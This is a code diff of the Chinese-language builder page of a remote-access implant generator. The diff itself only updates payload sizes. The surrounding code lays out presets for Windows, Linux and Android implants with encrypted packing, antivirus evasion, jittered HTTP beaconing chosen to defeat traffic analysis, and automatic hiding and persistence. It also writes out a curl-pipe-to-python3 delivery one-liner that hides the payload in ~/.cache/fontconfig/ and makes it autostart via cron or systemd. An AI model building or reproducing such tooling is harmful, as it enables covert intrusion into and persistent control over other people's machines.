@@ -1412,16 +1412,16 @@ details.adv:not([open]) .advbody{display:none}
         <div class="sbody">
           <div class="presets" id="presets">
             <button data-preset="quick" class="on">
-              <b>快速上线</b><span>C# · 加密壳 127 KB · 长连接，命令秒回</span>
+              <b>快速上线</b><span>C# · 加密壳 153 KB · 长连接，命令秒回</span>
             </button>
             <button data-preset="stealth">
-              <b>免杀优先</b><span>C# · 加壳 127 KB · 90s HTTP 轮询，无常驻连接</span>
+              <b>免杀优先</b><span>C# · 加壳 153 KB · 90s HTTP 轮询，无常驻连接</span>
             </button>
             <button data-preset="linux">
-              <b>Linux</b><span>.py 单文件 · 60 KB · 支持 curl | python3 一行命令</span>
+              <b>Linux</b><span>.py 单文件 · 73 KB · 支持 curl | python3 一行命令</span>
             </button>
             <button data-preset="mobile">
-              <b>安卓</b><span>APK · 37 KB · 需 5.0+</span>
+              <b>安卓</b><span>APK · 36 KB · 需 5.0+</span>
             </button>
           </div>
 
@@ -1449,9 +1449,9 @@ details.adv:not([open]) .advbody{display:none}
             <div class="advbody">
               <label>语言 / 形态</label>
               <select id="b-lang">
-                <option value="cs">C# 原生 exe（加壳约 127 KB / 裸 284 KB，需 .NET 4.0+ 且 64 位）</option>
-                <option value="linux">Linux 单文件 .py（约 60 KB，需 python3；支持 curl|python3 一行命令）</option>
-                <option value="apk">Android APK（约 37 KB，需 Android 5.0+）</option>
+                <option value="cs">C# 原生 exe（加壳约 153 KB / 裸 353 KB，需 .NET 4.0+ 且 64 位）</option>
+                <option value="linux">Linux 单文件 .py（约 73 KB，需 python3；支持 curl|python3 一行命令）</option>
+                <option value="apk">Android APK（约 36 KB，需 Android 5.0+）</option>
               </select>
               <div class="row">
                 <div style="flex:1"><label>端口</label><input id="b-port" value="18443"></div>
@@ -1570,7 +1570,7 @@ details.adv:not([open]) .advbody{display:none}
           <div class="presets" id="dv-src">
             <button data-src="build" class="on">
               <b>现场编一个 C#</b>
-              <span>127 KB · 3~8 秒 · 最省心</span>
+              <span>153 KB · 3~8 秒 · 最省心</span>
             </button>
             <button data-src="pick">
               <b>服务器上的已有文件</b>
@@ -3627,7 +3627,7 @@ const PRESETS = {
   quick:   {lang: "cs",  pack: true,  autopersist: true,  autohide: true,
             evasion: true, evasionStrict: false,
             mode: "session", tr: "tcp", sleep: 5,  jitter: 20,
-            hint: "C# 原生 exe + 加密壳，约 127 KB。长连接常驻，命令秒级回显，" +
+            hint: "C# 原生 exe + 加密壳，约 153 KB。长连接常驻，命令秒级回显，" +
                   "适合自己盯着操作。隐藏/持久化/对抗链同样是上线即自动执行。"},
   // 免杀优先：beacon + http，无常驻 socket，网络侧只见周期性 HTTPS 轮询；
   // sleep=90 + jitter=40 使间隔落在 54~126 秒随机，打散周期性 beaconing 特征；
@@ -3635,19 +3635,19 @@ const PRESETS = {
   stealth: {lang: "cs",  pack: true,  autopersist: true,  autohide: true,
             evasion: true, evasionStrict: true,
             mode: "beacon", tr: "http", sleep: 90, jitter: 40,
-            hint: "C# + 加密壳，约 127 KB。90 秒轮询（±40% 抖动）走 HTTP，无常驻连接、" +
+            hint: "C# + 加密壳，约 153 KB。90 秒轮询（±40% 抖动）走 HTTP，无常驻连接、" +
                   "外连无固定周期，抗流量分析最强。代价：命令最多等 90 秒才回。"},
   // Linux 轨：单 .py，目标机只需 python3。产物是脚本，一行命令走 curl | python3 -。
   linux:   {lang: "linux", pack: false, autopersist: true, autohide: true,
             evasion: false, evasionStrict: false,
             mode: "session", tr: "tcp", sleep: 5,  jitter: 20,
-            hint: "Linux 单文件 .py，约 60 KB，需 python3。生成后直接给出 " +
+            hint: "Linux 单文件 .py，约 73 KB，需 python3。生成后直接给出 " +
                   "curl -fsSL <链接> | python3 - 一行命令；落地即自隐藏到 " +
                   "~/.cache/fontconfig/ 并按 cron→systemd→shellrc 择优自启。"},
   mobile:  {lang: "apk", pack: false, autopersist: false, autohide: false,
             evasion: false, evasionStrict: false,
             mode: "session", tr: "tcp", sleep: 5,  jitter: 20,
-            hint: "Android APK，37 KB，需 Android 5.0+，装完要手动给权限。"},
+            hint: "Android APK，36 KB，需 Android 5.0+，装完要手动给权限。"},
 };
 
 function applyPreset(key) {
